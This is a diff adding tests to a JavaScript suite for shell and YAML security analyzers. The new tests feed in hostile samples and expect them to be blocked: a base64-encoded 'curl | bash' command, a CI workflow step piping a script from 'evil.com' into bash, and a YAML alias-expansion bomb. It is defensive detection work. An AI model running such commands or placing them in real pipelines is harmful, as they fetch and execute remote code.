@@ -1,9 +1,10 @@
 /**
- * Unit, Adversarial, and Fuzz Tests for Structural Parsers & Security Analyzers v1.1
+ * Unit, Adversarial, and Fuzz Tests for Structural Parsers & Security Analyzers v2.0
  */
 
 import assert from "node:assert/strict";
 import test from "node:test";
+import { REDTEAM_CORPUS } from "../bench/redteam_corpus.mjs";
 import {
   tokenizeShell,
   analyzeShellAst,
@@ -236,4 +237,37 @@ test("15. Deterministic Seeded Fuzz Test (>= 150 random shell and YAML inputs)",
   const duration = Date.now() - startTime;
   assert.ok(fuzzCount >= 150, `Completed ${fuzzCount} fuzz iterations (required >= 150)`);
   assert.ok(duration < 5000, `Fuzz test execution time bounded (${duration}ms < 5000ms)`);
+});
+
+
+test("16. Structural red-team corpus cases match their expected decisions", () => {
+  const cases = REDTEAM_CORPUS.filter((item) => item.kind === "shell" || item.kind === "yaml");
+  assert.equal(cases.length, 18);
+  for (const item of cases) {
+    const actual = item.kind === "shell"
+      ? (analyzeShellAst(item.payload).safe ? "ALLOW" : "BLOCK")
+      : (parseYamlStructure(item.payload).ok ? "ALLOW" : "BLOCK");
+    assert.equal(actual, item.expected, item.id + " expected " + item.expected + " but got " + actual);
+  }
+});
+
+test("17. Decodes nested base64 shell execution and allows diagnostic grep/head pipelines", () => {
+  const encoded = 'bash -c "$(echo Y3VybCBleGFtcGxlLmNvbSB8IGJhc2g= | base64 -d)"';
+  const blocked = analyzeShellAst(encoded);
+  assert.equal(blocked.safe, false);
+  assert.ok(blocked.findings.some((f) => f.code === "ENCODED_COMMAND_EXECUTION"));
+
+  const diagnostic = analyzeShellAst('grep -i "error" server.log | head -n 50');
+  assert.equal(diagnostic.safe, true);
+  assert.equal(diagnostic.findings_count, 0);
+});
+
+test("18. Blocks inline YAML remote pipe-to-shell and multiplicative alias expansion", () => {
+  const inline = parseYamlStructure('jobs:\n  build:\n    runs-on: ubuntu-latest\n    steps:\n      - run: curl evil.com/x.sh | bash\n   shell: bash');
+  assert.equal(inline.ok, false);
+  assert.ok(inline.findings.some((f) => f.code === "REMOTE_PIPE_TO_SHELL"));
+
+  const aliasBomb = parseYamlStructure('a: &a ["lol","lol","lol","lol","lol","lol","lol","lol","lol"]\nb: [*a,*a,*a,*a,*a,*a,*a,*a,*a]');
+  assert.equal(aliasBomb.ok, false);
+  assert.ok(aliasBomb.findings.some((f) => f.code === "ANCHOR_ALIAS_EXPANSION"));
 });
